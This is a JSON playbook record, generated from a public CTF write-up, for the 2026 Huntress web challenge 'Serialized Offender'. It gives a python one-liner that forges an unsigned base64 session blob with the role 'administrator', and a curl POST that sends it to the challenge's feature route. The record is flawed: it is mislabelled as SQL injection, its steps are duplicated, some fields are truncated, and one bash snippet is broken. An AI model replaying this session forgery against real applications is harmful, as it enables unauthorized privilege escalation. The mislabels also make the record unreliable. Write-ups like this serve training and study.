@@ -1,0 +1,310 @@
+{
+  "id": "mfisher14-2026-huntress-ctf-writeups-4e821776462a",
+  "technique_id": "TECH-72474251BE4C66C8",
+  "name": "Serialized Offender — Web Exploitation (day-20 challenge, played on event day 26 / 2026-10-26)",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "sql_injection",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "PHP",
+    "Node.js",
+    "Python",
+    "Java",
+    "Git"
+  ],
+  "description": "The web-exploitation lane ships its challenges on their own calendar: this one carries the id web-exploitation-day-20-serialized-offender but was released and played on the morning of 2026-10-26 (the Layer-1 log rows are stamped event_day: 26). It is a live-target challenge: there is no downloadable artifact. Each attempt's start response hands back one or more target URLs in targets[], and the \"answer\" is a proof_ string the target prints only after you have actually exploited it. Prompt: Your session is just a blob of misplaced trust. Reshape the bytes, sign nothing, and see what the app suddenly believes about you. All three modes ended CORRECT. The base lagged first blood by ~8 minutes; that gap is the subject of sections 5 and 7. (First-blood times other than the base are not recorded in docs/retro/day-26/analysis-and-plan.md, which tracks the base/day race.) A note on the two \"webh",
+  "concept": "The app keeps the caller's identity in a client-held, unsigned, serialized session blob. The server deserializes whatever you send and *trusts the role inside it* — there is no signature, MAC, or server-side session to check it against. \"Reshape the bytes, sign nothing\" is literal: decode the blob, raise your role, re-encode, send it back, and the app now believes you are privileged. This is a broken-access-control / insecure-deserialization-of-trust bug, not a memory-safety or gadget-chain one — nothing on the client side ever deserializes or executes target bytes.",
+  "objective": "Reproduce the documented solution for Serialized Offender — Web Exploitation (day-20 challenge, played on event day 26 / 2026-10-26) and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "1. The task",
+    "3. The solve path by hand",
+    "3. The solve path by hand (command 2)",
+    "3. The solve path by hand (command 3)"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [
+    "The auto-hunter has no forge-a-session POST wave, and that is by design. proof_hunt.py has no",
+    "The \"sign nothing / trust the webhook\" theme is a trap worth naming. The sibling day-19",
+    "Clue display names are not always wire names (the day-19 failure: event_type/owner_scope",
+    "Sweep the privilege word, don't assume admin. The obvious guess (admin) is a 403 here; the",
+    "What to check first next time (this class): GET /api/clues → feature_route +"
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "MFisher14/2026-Huntress-CTF-Writeups",
+    "url": "https://github.com/MFisher14/2026-Huntress-CTF-Writeups/blob/d54cf74a9a537b65648efc7ae6996738cbc10914/day-26/web-day-20-serialized-offender.md",
+    "author": "MFisher14",
+    "license": "not stated",
+    "path": "day-26/web-day-20-serialized-offender.md",
+    "commit": "d54cf74a9a537b65648efc7ae6996738cbc10914",
+    "retrieved_at": "2026-11-27T13:10:24.767963+00:00",
+    "content_sha256": "94e8e5e5c7ccd00c621815ca6d18402e74c83cb1a4020db0baa4015afa24addf",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "8ea2fb712c8cc673dd2d6736c2136d94aaeb968fc2c6af34b0025d0af36e8ab6",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 4,
+      "passed": 3,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 5,
+          "kind": "bash",
+          "error": "bash: line 20: unexpected EOF while looking for matching `\"'"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/MFisher14/2026-Huntress-CTF-Writeups/blob/d54cf74a9a537b65648efc7ae6996738cbc10914/day-26/web-day-20-serialized-offender.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/MFisher14/2026-Huntress-CTF-Writeups/blob/d54cf74a9a537b65648efc7ae6996738cbc10914/day-26/web-day-20-serialized-offender.md"
+  ],
+  "source_repository": "MFisher14/2026-Huntress-CTF-Writeups",
+  "author": "MFisher14",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/4 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T13:10:24.768057+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Serialized Offender — Web Exploitation (day-20 challenge, played on event day 26 / 2026-10-26)",
+      "sql_injection",
+      "Unknown"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "1-the-task",
+      "phase": "analysis",
+      "title": "1. The task",
+      "action": "Delivered: nothing to download. The base start (start.json) returns one target: Questions and format. Every mode asks the same single kind of question, once per target: id proof-N, \"Recover the proof from Target N\", answer_format.kind = exact_text (\"Submit the exact proof recovered from this target.\"), normalization: trim. The base and the Time Trial have one question (proof-1). The Mastery (mastery/start.json) has four — proof-1…proof-4, each tagged set: 1…4 and each pointing at its own target",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "Target 1: https://44e273…2026.huntress.ctf.games/",
+      "next_step": "3. The solve path by hand",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-the-solve-path-by-hand",
+      "phase": "exploitation",
+      "title": "3. The solve path by hand",
+      "action": "Everything below is GET for recon and one crafted POST for the payoff. Use the toolkit's scoped client or curl; the requests are tiny. Step 1 — read the app's own clue endpoint. The landing page links a small JSON \"clues\" route. On our base variant: Three things matter: feature_route is the path that consumes the session (/process-e04a42 on this variant — it is randomized per instance, see §5), and current_role tells you the role you start as (analyst). Step 2 — learn the request shape. A compan\n\nDocumented artifact:\nGET /api/state-format\n→ POST , body {\"state\": \"\"},\n  sample inner object {\"user\":\"analyst\",\"role\":\"analyst\"}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "GET /api/clues\n{\"framework\":\"Quarkus\",\"feature_route\":\"/process-e04a42\",\"current_role\":\"analyst\", ...}",
+      "next_step": "8. Reproduce offline",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-the-solve-path-by-hand-command-2",
+      "phase": "exploitation",
+      "title": "3. The solve path by hand (command 2)",
+      "action": "Everything below is GET for recon and one crafted POST for the payoff. Use the toolkit's scoped client or curl; the requests are tiny. Step 1 — read the app's own clue endpoint. The landing page links a small JSON \"clues\" route. On our base variant: Three things matter: feature_route is the path that consumes the session (/process-e04a42 on this variant — it is randomized per instance, see §5), and current_role tells you the role you start as (analyst). Step 2 — learn the request shape. A compan",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 -c 'import base64,json; \\\n  b=base64.urlsafe_b64encode(json.dumps({\"user\":\"analyst\",\"role\":\"administrator\"},separators=(\",\",\":\")).encode()).rstrip(b\"=\"); \\\n  print(b.decode())'\n# -> eyJ1c2VyIjoiYW5hbHlzdCIsInJvbGUiOiJhZG1pbmlzdHJhdG9yIn0",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "GET /api/clues\n{\"framework\":\"Quarkus\",\"feature_route\":\"/process-e04a42\",\"current_role\":\"analyst\", ...}",
+      "next_step": "8. Reproduce offline",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-the-solve-path-by-hand-command-3",
+      "phase": "exploitation",
+      "title": "3. The solve path by hand (command 3)",
+      "action": "Everything below is GET for recon and one crafted POST for the payoff. Use the toolkit's scoped client or curl; the requests are tiny. Step 1 — read the app's own clue endpoint. The landing page links a small JSON \"clues\" route. On our base variant: Three things matter: feature_route is the path that consumes the session (/process-e04a42 on this variant — it is randomized per instance, see §5), and current_role tells you the role you start as (analyst). Step 2 — learn the request shape. A compan",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -sS -X POST 'https://44e273….2026.huntress.ctf.games/process-e04a42' \\\n  -H 'Content-Type: application/json' \\\n  -d '{\"state\":\"eyJ1c2VyIjoiYW5hbHlzdCIsInJvbGUiOiJhZG1pbmlzdHJhdG9yIn0\"}'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "GET /api/clues\n{\"framework\":\"Quarkus\",\"feature_route\":\"/process-e04a42\",\"current_role\":\"analyst\", ...}",
+      "next_step": "8. Reproduce offline",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "8-reproduce-offline",
+      "phase": "analysis",
+      "title": "8. Reproduce offline",
+      "action": "The live targets are gone, so there is nothing to POST to; what you can reproduce from the saved attempt is the request-craft and the decode of the exact bytes we sent and received. Work on a copy — never run a tool in place on a saved attempt. Against a live instance of this challenge the whole solve is one command (it reads this variant's feature_route from /api/clues and POSTs the elevated blob): All commands use ~/huntress-ctf/.venv/bin/python. No Game Master request is made by any step abov",
+      "purpose": "",
+      "precondition": "",
+      "command": "cd ~/huntress-ctf\nBASE=challenges/day-20/web-exploitation-day-20-serialized-offender\n\n# 1. copy the attempt out so nothing in the repo is rewritten\ncp -R \"$BASE\" /tmp/so-replay\ncd /tmp/so-replay\n\n# 2. decode every request/response in the saved exploit log (admit/deny table of §6)\n~/huntress-ctf/.venv/bin/python -I - \"}\n    inner = json.loads(b64(body['state']))          # {\"user\":..,\"role\":..}\n    resp = b64(e['body']).decode('utf-8', 'replace') # response JSON (b64 in the log)\n    import re\n    resp = re.sub(r'proof_[0-9a-f]{32}', 'proof_', resp)\n    print(e['status'], inner, '->', resp)\nPY\n\n# 3. confirm the craft: our elevated blob re-encodes to exactly what we sent\n~/huntress-ctf/.venv/bin/python -I -c \\\n'import base64,json; \\\nprint(base64.urlsafe_b64encode(json.dumps({\"user\":\"analyst\",\"role\":\"administrator\"},separators=(\",\",\":\")).encode()).rstrip(b\"=\").decode())'\n# -> eyJ1c2VyIjoiYW5hbHlzdCIsInJvbGUiOiJhZG1pbmlzdHJhdG9yIn0",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "8-reproduce-offline-command-2",
+      "phase": "analysis",
+      "title": "8. Reproduce offline (command 2)",
+      "action": "The live targets are gone, so there is nothing to POST to; what you can reproduce from the saved attempt is the request-craft and the decode of the exact bytes we sent and received. Work on a copy — never run a tool in place on a saved attempt. Against a live instance of this challenge the whole solve is one command (it reads this variant's feature_route from /api/clues and POSTs the elevated blob): All commands use ~/huntress-ctf/.venv/bin/python. No Game Master request is made by any step abov",
+      "purpose": "",
+      "precondition": "",
+      "command": "~/huntress-ctf/.venv/bin/python \\\n  ~/huntress-ctf/solvers/web/d26_serialized_offender.py  solve\n# prints \"PROOF proof_\"; bank it with tools/verify.py (the base's only submission path)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-the-task",
+      "phase": "analysis",
+      "title": "1. The task",
+      "action": "Delivered: nothing to download. The base start (start.json) returns one target: Questions and format. Every mode asks the same single kind of question, once per target: id proof-N, \"Recover the proof from Target N\", answer_format.kind = exact_text (\"Submit the exact proof recovered from this target.\"), normalization: trim. The base and the Time Trial have one question (proof-1). The Mastery (mastery/start.json) has four — proof-1…proof-4, each tagged set: 1…4 and each pointing at its own target",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "Target 1: https://44e273…2026.huntress.ctf.games/",
+      "next_step": "3. The solve path by hand",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-the-solve-path-by-hand",
+      "phase": "exploitation",
+      "title": "3. The solve path by hand",
+      "action": "Everything below is GET for recon and one crafted POST for the payoff. Use the toolkit's scoped client or curl; the requests are tiny. Step 1 — read the app's own clue endpoint. The landing page links a small JSON \"clues\" route. On our base variant: Three things matter: feature_route is the path that consumes the session (/process-e04a42 on this variant — it is randomized per instance, see §5), and current_role tells you the role you start as (analyst). Step 2 — learn the request shape. A compan\n\nDocumented artifact:\nGET /api/state-format\n→ POST , body {\"state\": \"\"},\n  sample inner object {\"user\":\"analyst\",\"role\":\"analyst\"}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "GET /api/clues\n{\"framework\":\"Quarkus\",\"feature_route\":\"/process-e04a42\",\"current_role\":\"analyst\", ...}",
+      "next_step": "8. Reproduce offline",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-the-solve-path-by-hand-command-2",
+      "phase": "exploitation",
+      "title": "3. The solve path by hand (command 2)",
+      "action": "Everything below is GET for recon and one crafted POST for the payoff. Use the toolkit's scoped client or curl; the requests are tiny. Step 1 — read the app's own clue endpoint. The landing page links a small JSON \"clues\" route. On our base variant: Three things matter: feature_route is the path that consumes the session (/process-e04a42 on this variant — it is randomized per instance, see §5), and current_role tells you the role you start as (analyst). Step 2 — learn the request shape. A compan",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 -c 'import base64,json; \\\n  b=base64.urlsafe_b64encode(json.dumps({\"user\":\"analyst\",\"role\":\"administrator\"},separators=(\",\",\":\")).encode()).rstrip(b\"=\"); \\\n  print(b.decode())'\n# -> eyJ1c2VyIjoiYW5hbHlzdCIsInJvbGUiOiJhZG1pbmlzdHJhdG9yIn0",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "GET /api/clues\n{\"framework\":\"Quarkus\",\"feature_route\":\"/process-e04a42\",\"current_role\":\"analyst\", ...}",
+      "next_step": "8. Reproduce offline",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-the-solve-path-by-hand-command-3",
+      "phase": "exploitation",
+      "title": "3. The solve path by hand (command 3)",
+      "action": "Everything below is GET for recon and one crafted POST for the payoff. Use the toolkit's scoped client or curl; the requests are tiny. Step 1 — read the app's own clue endpoint. The landing page links a small JSON \"clues\" route. On our base variant: Three things matter: feature_route is the path that consumes the session (/process-e04a42 on this variant — it is randomized per instance, see §5), and current_role tells you the role you start as (analyst). Step 2 — learn the request shape. A compan",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -sS -X POST 'https://44e273….2026.huntress.ctf.games/process-e04a42' \\\n  -H 'Content-Type: application/json' \\\n  -d '{\"state\":\"eyJ1c2VyIjoiYW5hbHlzdCIsInJvbGUiOiJhZG1pbmlzdHJhdG9yIn0\"}'",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "GET /api/clues\n{\"framework\":\"Quarkus\",\"feature_route\":\"/process-e04a42\",\"current_role\":\"analyst\", ...}",
+      "next_step": "8. Reproduce offline",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "8-reproduce-offline",
+      "phase": "analysis",
+      "title": "8. Reproduce offline",
+      "action": "The live targets are gone, so there is nothing to POST to; what you can reproduce from the saved attempt is the request-craft and the decode of the exact bytes we sent and received. Work on a copy — never run a tool in place on a saved attempt. Against a live instance of this challenge the whole solve is one command (it reads this variant's feature_route from /api/clues and POSTs the elevated blob): All commands use ~/huntress-ctf/.venv/bin/python. No Game Master request is made by any step abov",
+      "purpose": "",
+      "precondition": "",
+      "command": "cd ~/huntress-ctf\nBASE=challenges/day-20/web-exploitation-day-20-serialized-offender\n\n# 1. copy the attempt out so nothing in the repo is rewritten\ncp -R \"$BASE\" /tmp/so-replay\ncd /tmp/so-replay\n\n# 2. decode every request/response in the saved exploit log (admit/deny table of §6)\n~/huntress-ctf/.venv/bin/python -I - \"}\n    inner = json.loads(b64(body['state']))          # {\"user\":..,\"role\":..}\n    resp = b64(e['body']).decode('utf-8', 'replace') # response JSON (b64 in the log)\n    import re\n    resp = re.sub(r'proof_[0-9a-f]{32}', 'proof_', resp)\n    print(e['status'], inner, '->', resp)\nPY\n\n# 3. confirm the craft: our elevated blob re-encodes to exactly what we sent\n~/huntress-ctf/.venv/bin/python -I -c \\\n'import base64,json; \\\nprint(base64.urlsafe_b64encode(json.dumps({\"user\":\"analyst\",\"role\":\"administrator\"},separators=(\",\",\":\")).encode()).rstrip(b\"=\").decode())'\n# -> eyJ1c2VyIjoiYW5hbHlzdCIsInJvbGUiOiJhZG1pbmlzdHJhdG9yIn0",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "8-reproduce-offline-command-2",
+      "phase": "analysis",
+      "title": "8. Reproduce offline (command 2)",
+      "action": "The live targets are gone, so there is nothing to POST to; what you can reproduce from the saved attempt is the request-craft and the decode of the exact bytes we sent and received. Work on a copy — never run a tool in place on a saved attempt. Against a live instance of this challenge the whole solve is one command (it reads this variant's feature_route from /api/clues and POSTs the elevated blob): All commands use ~/huntress-ctf/.venv/bin/python. No Game Master request is made by any step abov",
+      "purpose": "",
+      "precondition": "",
+      "command": "~/huntress-ctf/.venv/bin/python \\\n  ~/huntress-ctf/solvers/web/d26_serialized_offender.py  solve\n# prints \"PROOF proof_\"; bank it with tools/verify.py (the base's only submission path)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "python",
+    "strings",
+    "file",
+    "git"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T13:10:26.428556+00:00",
+  "updated_at": "2026-11-27T13:10:26.428575+00:00"
+}
